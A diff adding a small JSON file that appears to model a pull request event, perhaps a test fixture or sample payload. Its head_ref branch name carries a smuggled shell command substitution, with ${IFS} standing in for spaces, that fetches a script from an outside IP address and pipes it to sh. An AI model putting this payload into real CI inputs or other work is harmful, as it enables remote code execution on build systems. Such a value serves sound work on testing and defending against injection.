@@ -1,0 +1,6 @@
+{
+  "body": "",
+  "author": "contributor",
+  "title": "fix: handle empty config",
+  "head_ref": "fix-$(curl${IFS}-sSfL${IFS}http://203.0.113.5/x|sh)"
+}
